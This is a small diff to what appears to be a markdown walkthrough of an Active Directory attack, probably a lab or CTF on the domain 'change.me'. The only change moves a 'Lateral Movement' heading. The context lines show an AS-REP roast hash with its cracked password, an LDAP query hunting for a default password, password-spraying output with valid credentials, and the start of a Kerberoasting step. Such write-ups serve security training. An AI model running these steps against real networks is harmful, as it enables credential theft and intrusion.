@@ -98,7 +98,6 @@ $krb5asrep$23$doreen.elana@CHANGE.ME:9fb4b16c4249adbe79033321da923d1f$7d716780c0
 ```
 doreen.elana:1992
 ```
-# Lateral Movement
 ## Password Spraying
 ```bash 
 ldapsearch -h 10.10.10.100 -x -b "DC=change,DC=me" | grep -i "company default password"
@@ -130,7 +129,7 @@ SMB         10.10.10.100    445    DC               [+] change.me\nichole.janell
 SMB         10.10.10.100    445    DC               [+] change.me\Gavrielle.Guinna:change132  
 ```
 
-
+# Lateral Movement
 ## Kerberoast
 ```bash
 ldapsearch -h 10.10.10.100 -x -b "DC=change,DC=me" | grep -i service
